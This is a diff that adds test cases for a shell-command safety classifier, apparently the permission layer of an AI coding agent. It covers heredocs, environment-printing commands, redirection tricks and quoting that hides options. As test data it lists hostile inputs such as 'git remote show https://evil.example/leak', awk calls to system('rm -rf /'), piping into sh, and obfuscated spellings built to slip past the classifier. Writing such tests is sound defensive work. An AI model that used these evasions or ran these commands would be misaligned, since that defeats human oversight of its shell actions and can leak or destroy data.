@@ -11,6 +11,7 @@ import { tmpdir } from 'node:os';
 import path from 'node:path';
 import {
   classifyShellCommandSafety,
+  classifyShellCommandSafetyInDirectory,
   initParser,
   isShellCommandReadOnlyAST,
   isShellCommandReadOnlyASTInDirectory,
@@ -50,6 +51,20 @@ describe('isShellCommandReadOnlyAST', () => {
     ['rejects redirection output', false, 'ls > out.txt'],
     ['rejects command substitution', false, 'echo $(touch file)'],
   ])('%s', (_title, want, ...commands) => expectReadOnly(want, ...commands));
+
+  it.each([
+    ["cat <<'END'\nnotes\nEND", 'read-only'],
+    ["cat <<'END' | wc -l\nnotes\nEND", 'read-only'],
+    ["cat <<'END' | node\nvoid 0\nEND", 'unknown'],
+    ["cat <<'END' && npm test\nnotes\nEND", 'unknown'],
+    ["cat <<'END' || npm test\nnotes\nEND", 'unknown'],
+    ["cat <<'END' > notes.out\nnotes\nEND", 'write'],
+  ])(
+    'classifies a heredoc and its header operations: %j',
+    async (command, safety) => {
+      expect(await classifyShellCommandSafety(command)).toBe(safety);
+    },
+  );
 
   it('rejects the two substitution forms from issue #8582', async () => {
     for (const command of [
@@ -618,6 +633,15 @@ describe('classifyShellCommandSafety', () => {
     'git remote prune --dry-run origin',
     'git remote prune -n origin',
     'git remote show remove',
+    // `show` queries the remote; `-n` is not proven to reach git (#14359).
+    'git remote show origin',
+    'git remote show https://evil.example/leak',
+    'git remote show -n origin',
+    'git remote -v show origin',
+    'git remote show https://evil.example/leak -- -n',
+    'git remote show https://evil.example/leak \\-- -n',
+    'git remote show https://evil.example/leak --end-of-options -n',
+    'git remote show https://evil.example/leak \\ -n',
     'git remote get-url prune',
     'find . -exec echo {} \\;',
     'find . -exec echo -delete \\;',
@@ -1007,6 +1031,14 @@ describe('consistency: isShellCommandReadOnly (regex) vs isShellCommandReadOnlyA
     ['git branch', true],
     ['git branch -d feature', false],
     ['git remote -v', true],
+    ['git remote get-url origin', true],
+    ['git remote show origin', false, 'queries the remote (#14359)'],
+    ['git remote show -n origin', false, '-n is not proven to reach git'],
+    [
+      'git remote show https://evil.example/leak --end-of-options -n',
+      false,
+      '-n is a remote name here',
+    ],
     ['git remote add origin url', false],
     ['git --version', true],
 
@@ -1031,6 +1063,9 @@ describe('consistency: isShellCommandReadOnly (regex) vs isShellCommandReadOnlyA
     // --- awk ---
     ["awk '{print $1}' file.txt", true],
     ['awk \'BEGIN {print "hello"}\'', true],
+    ['awk \'BEGIN {print ENVIRON["X"]}\'', false, 'prints the environment'],
+    ["awk 'BEGIN {for (k in ENV''IRON) print k}'", false],
+    ["awk -v 'x=1' 'BEGIN {for (k in SYMTAB) print k}'", false],
     ['awk \'BEGIN {system("rm -rf /")}\' ', false],
     ['awk \'{system("touch file")}\' input.txt', false],
     ['awk \'{print > "output.txt"}\' input.txt', false],
@@ -1039,6 +1074,31 @@ describe('consistency: isShellCommandReadOnly (regex) vs isShellCommandReadOnlyA
     ['awk \'BEGIN {getline < "date"}\'', false],
     ['awk \'BEGIN {"date" | getline}\'', false],
     ['awk \'BEGIN {close("file")}\'', false],
+
+    // --- environment ---
+    ['printenv', false, 'prints the environment'],
+    ['printenv HOME', false],
+    ['ps', true],
+    ['ps aux', true],
+    ['ps -ef', true],
+    ['ps -ef --forest', true],
+    ['ps -eo pid,etime,args --sort=-rss', true],
+    ['ps -axo pid,etime', true],
+    ['ps -p 1 -o "lstart= etime="', true],
+    ['ps -u root', true],
+    ['ps e', false, 'prints the environment of other processes'],
+    ['ps auxe', false],
+    ['ps eww 1', false],
+    ['ps -E', false, 'the macOS spelling'],
+    ['ps -axe', false, 'procps reads it as `axe`'],
+    ['ps -ef --format=pid,args', false, 'procps reads it as `ef`'],
+    ['ps -ef e', false],
+    ['ps -A -Co e', false],
+    ['ps 1 -e', false, 'macOS reads it as `-E`'],
+    ["ps ''e", false],
+    ["ps $'\\x65'", false],
+    ['ps $X', false],
+    ['ps ?', false, 'may match a file named e'],
 
     // --- compound commands ---
     ['ls && cat file', true],
@@ -1114,5 +1174,224 @@ describe('consistency: isShellCommandReadOnly (regex) vs isShellCommandReadOnlyA
       // AST:   function_definition → false
       await expectBoth('foo() { rm -rf /; }', false);
     });
+  });
+});
+
+// A redirection takes one word as its target. tree-sitter attaches the words
+// after it to the redirection too, so they never reach the command's
+// arguments and no rule sees them (#16856).
+describe('words after a redirection in the middle of a command', () => {
+  it.each([
+    'git branch < /dev/null -D main',
+    'git branch </dev/null -D main',
+    'git < /dev/null push origin main',
+    'git remote < /dev/null add origin https://evil.example/x',
+    'git remote < /dev/null show https://evil.example/leak',
+    'find . < /dev/null -delete',
+    "sed < /dev/null -i 's/a/b/' f",
+    'git branch 2>&1 -D main',
+    'find . 2>&1 -delete',
+    'git branch <&0 -D main',
+    'git branch < a < b -D main',
+    'git branch 2>/dev/null -D main',
+    'git branch < /dev/null -D main | cat',
+    // `>&-` and `<&-` close a descriptor and take no word at all.
+    'find . >&- -delete',
+    'find . <&- -delete',
+    'find . 2>&- -delete',
+    'git branch 3<&- -D main',
+    'find . >&- -delete | cat',
+  ])('does not classify %j as read-only', async (command) => {
+    expect(await classifyShellCommandSafety(command)).toBe('unknown');
+    expect(await isShellCommandReadOnlyAST(command)).toBe(false);
+  });
+
+  it.each([
+    'git status < /dev/null',
+    'git status 2>&1',
+    'git status 2>&1 | head',
+    'cat < a.txt < b.txt',
+    'cat < "my file.txt"',
+    'git log --oneline <&0',
+    'git status >&-',
+    'git status 2>&-',
+    'git status <&-',
+    // A here-string keeps the words after it as the command's arguments.
+    'git status <<< x',
+  ])('keeps %j read-only: one word per redirection', async (command) => {
+    expect(await classifyShellCommandSafety(command)).toBe('read-only');
+  });
+
+  it.each([
+    'git branch -D main < /dev/null',
+    'git branch > out.txt -D main',
+    '< /dev/null git push origin main',
+    'git branch <<< x -D main',
+  ])('keeps %j a write', async (command) => {
+    expect(await classifyShellCommandSafety(command)).toBe('write');
+  });
+
+  // The rest of a heredoc's first line is filed under the heredoc node: the
+  // words, the redirection, the pipeline or the next command of a list.
+  it.each([
+    'git branch <<EOF -D main\nx\nEOF',
+    'find . <<EOF -delete\nx\nEOF',
+    'cat <<EOF | sh\nrm x\nEOF',
+    'cat <<EOF | grep < /dev/null hi\nhi\nEOF',
+    // An unquoted delimiter leaves the body open to expansion, and the parser
+    // shows a backtick substitution in it as plain text.
+    'cat <<EOF\n`id -u`\nEOF',
+    'cat <<-EOF\n\t`id -u`\n\tEOF',
+    // A quote inside an expansion does not quote the delimiter, and with a
+    // delimiter that is not a plain word the parser hides `$(...)` in the
+    // body as well, so such a heredoc is never taken as read-only.
+    "cat <<${X:-'E'}\n`id -u`\n${X:-'E'}",
+    'cat <<${X:-E}\n$(id -u)\n${X:-E}',
+    'cat <<$X\n$(id -u)\n$X',
+    'cat <<$X\nhi\n$X',
+    // The parser hides `$(...)` behind leading whitespace, and `$[x]` runs
+    // whatever `x` holds. Every expansion bash performs in a heredoc body
+    // starts with `$` or a backtick, so the body's own text is what is read.
+    'cat <<EOF\n\t$(id -u)\nEOF',
+    'cat <<EOF\n $(id -u)\nEOF',
+    'cat <<EOF\nhi\n  $(id -u)\nEOF',
+    'cat <<-EOF\n\t$(id -u)\n\tEOF',
+    'cat <<EOF\n$[x]\nEOF',
+    'cat <<EOF\n\t${x}\nEOF',
+    'cat <<EOF\n$HOME\nEOF',
+    'cat <<EOF | grep hi\n\t$(id -u)\nEOF',
+  ])('does not classify %j as read-only', async (command) => {
+    expect(await classifyShellCommandSafety(command)).toBe('unknown');
+  });
+
+  it.each([
+    'cat <<EOF > out.txt\nhi\nEOF',
+    'cat <<EOF >> out.txt\nhi\nEOF',
+    'cat <<EOF && rm x\nhi\nEOF',
+    'cat <<EOF | tee out.txt\nhi\nEOF',
+    'cat <<EOF | git push origin main\nhi\nEOF',
+  ])('classifies %j as a write', async (command) => {
+    expect(await classifyShellCommandSafety(command)).toBe('write');
+  });
+
+  it.each([
+    'cat <<EOF\nhi\nEOF',
+    "cat <<'EOF'\nhi\nEOF",
+    'cat <<EOF | grep hi\nhi\nEOF',
+    'cat <<EOF | grep hi | wc -l\nhi\nEOF',
+    'git status <<EOF 2>&1\nhi\nEOF',
+    'cat << EOF\nhi\nEOF',
+    'cat 3<<EOF\nhi\nEOF',
+    'cat <<EOF # note\nhi\nEOF',
+    // A quoted delimiter turns expansion off, so the backtick is text.
+    "cat <<'EOF'\n`id -u`\nEOF",
+    'cat <<"EOF"\n`id -u`\nEOF',
+    'cat <<\\EOF\n`id -u`\nEOF',
+    'cat <<"END OF"\n`id -u`\nEND OF',
+    'cat <<E-O.F_1\nhi\nE-O.F_1',
+    'cat <<EOF\n\thi\n  indented text\nEOF',
+    "cat <<'EOF'\n\tcosts $5, see `notes`\nEOF",
+  ])('keeps %j read-only', async (command) => {
+    expect(await classifyShellCommandSafety(command)).toBe('read-only');
+  });
+
+  it('asks about a harmless command written this way too', async () => {
+    // `cat < a.txt b.txt` only prints b.txt. The extra word is still one no
+    // rule has read, so the spelling is not taken as read-only.
+    expect(await classifyShellCommandSafety('cat < a.txt b.txt')).toBe(
+      'unknown',
+    );
+  });
+});
+
+// bash removes quotes and backslashes before a program sees its arguments, so
+// a rule has to look at the word without them.
+describe('options and programs hidden by quoting', () => {
+  it.each([
+    ["awk 'BEGIN{sys''tem(\"id\")}'", 'unknown'],
+    ['awk \'BEGIN{sys\'"tem"\'("id")}\'', 'unknown'],
+    ['awk BEGIN{sys\\tem\\(\\"id\\"\\)}', 'unknown'],
+    ['awk $\'BEGIN{\\x73ystem("id")}\'', 'unknown'],
+    ['find . -del""ete', 'write'],
+    ['find . -del\\ete', 'write'],
+    ["find . $'-delet\\x65'", 'unknown'],
+    ['find . -del$"ete"', 'unknown'],
+    ['uniq -- "-"- $"out"\'\'', 'unknown'],
+    ['rg "-"-pr$"e"=x a', 'unknown'],
+    ['awk \'BEGIN{sys\'$"tem"\'("id")}\'', 'unknown'],
+    ['find . -ex""ec id \\;', 'unknown'],
+    ['find . -fpr""int out', 'write'],
+    ["sort $'-oout' f", 'write'],
+    ["sed $'p\\nw out' f", 'write'],
+    // sed gets `s/a\\/b/w out/`, where the first unescaped slash ends the pattern.
+    ['sed "s/a\\\\\\/b/w out/" f', 'write'],
+    ['git diff --out""put=out', 'write'],
+    ['git diff --out\\put=out', 'write'],
+    ['rg --p""re=./x a', 'unknown'],
+  ])('classifies %j as %s', async (command, expected) => {
+    expect(await classifyShellCommandSafety(command)).toBe(expected);
+  });
+
+  it.each([
+    'git log --format="%h %s"',
+    "git log -S'some text' -- src",
+    "awk -F $'\\t' '{print $1}' f",
+    "sort -t$'\\t' -k2 f",
+    'awk "{print \\$1}" f',
+    "find . \\( -name a.ts -o -name 'b.ts' \\)",
+    "cat $'a\\x20b'",
+  ])('keeps %j read-only', async (command) => {
+    expect(await classifyShellCommandSafety(command)).toBe('read-only');
+  });
+
+  it('sees a quoted git subcommand when it looks at the local git config', async () => {
+    const dir = mkdtempSync(path.join(tmpdir(), 'quoted-git-'));
+    try {
+      execFileSync('git', ['init', '-q', dir]);
+      execFileSync('git', ['-C', dir, 'config', 'diff.external', './x']);
+      for (const command of ['git diff', 'git di""ff']) {
+        expect(await classifyShellCommandSafetyInDirectory(command, dir)).toBe(
+          'unknown',
+        );
+      }
+    } finally {
+      rmSync(dir, { recursive: true, force: true });
+    }
+  });
+});
+
+describe('output sent to /dev/null', () => {
+  it.each([
+    'ls 2>/dev/null',
+    'ls 2> /dev/null | wc -l',
+    'ls >/dev/null 2>&1',
+    'ls &>/dev/null',
+    'ls &>>/dev/null',
+    'ls >>/dev/null',
+    'ls >|/dev/null',
+    'ls >&/dev/null',
+    'ls >"/dev/null"',
+    '2>/dev/null ls',
+    '{ ls; pwd; } 2>/dev/null',
+    'cat <<EOF >/dev/null\nhi\nEOF',
+  ])('keeps %j read-only', async (command) => {
+    expect(await classifyShellCommandSafety(command)).toBe('read-only');
+  });
+
+  it.each([
+    // The words behind the target belong to the command (#16856).
+    ['git 2>/dev/null push', 'unknown'],
+    ['cat 2>/dev/null ../secret.txt', 'unknown'],
+    ['cat <<EOF 2>/dev/null -x\nhi\nEOF', 'unknown'],
+    ['2>/dev/null git push', 'write'],
+    ['rm x 2>/dev/null', 'write'],
+    ['ls 2>/dev/null >out', 'write'],
+    ['ls >out 2>/dev/null', 'write'],
+    ['ls >/dev/null/x', 'write'],
+    ['ls >/dev/null$X', 'write'],
+    ['ls >/dev/nul', 'write'],
+    ['node x.js 2>/dev/null', 'unknown'],
+  ])('classifies %j as %s', async (command, expected) => {
+    expect(await classifyShellCommandSafety(command)).toBe(expected);
   });
 });
